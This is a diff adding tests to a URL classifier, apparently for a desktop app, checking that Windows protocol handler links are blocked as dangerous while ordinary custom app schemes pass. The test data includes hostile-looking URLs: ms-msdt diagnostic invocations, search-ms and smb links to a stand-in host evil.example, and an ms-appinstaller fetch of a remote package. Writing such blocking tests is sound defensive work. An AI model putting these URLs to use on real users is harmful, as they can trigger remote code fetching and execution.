@@ -39,6 +39,31 @@ describe('classifyExternalUrl — safe external (custom app schemes)', () => {
   })
 })
 
+describe('classifyExternalUrl — Windows protocol handlers that run or fetch things', () => {
+  it.each([
+    ['ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=x"'],
+    ['ms-msdt://id PCWDiagnostic'],
+    ['search-ms:query=invoice&crumb=location:\\\\evil.example\\share'],
+    ['search:query=x&crumb=location:\\\\evil.example\\share'],
+    ['smb://evil.example/share/file.exe'],
+    ['ms-officecmd:{"LaunchOfficeAppForResult":{}}'],
+    ['ms-appinstaller:?source=https://evil.example/app.msix'],
+    ['MS-MSDT:/id x'],
+    ['  smb://evil.example/share  '],
+  ])('blocks %s', (url) => {
+    const result = classifyExternalUrl(url)
+    expect(result.kind).toBe('dangerous')
+    expect(formatBlockedUrlError(result)).toContain('URL blocked')
+    expect(isSafeExternalUrl(url)).toBe(false)
+  })
+
+  it('still lets ordinary custom app schemes through', () => {
+    expect(classifyExternalUrl('obsidian://open?vault=mine').kind).toBe('safe-external')
+    expect(classifyExternalUrl('vscode://file/x').kind).toBe('safe-external')
+    expect(classifyExternalUrl('https://example.com/search?q=smb').kind).toBe('safe-external')
+  })
+})
+
 describe('classifyExternalUrl — internal deep links', () => {
   it('classifies craftagents:// as internal-deeplink', () => {
     expect(classifyExternalUrl('craftagents://settings').kind).toBe('internal-deeplink')
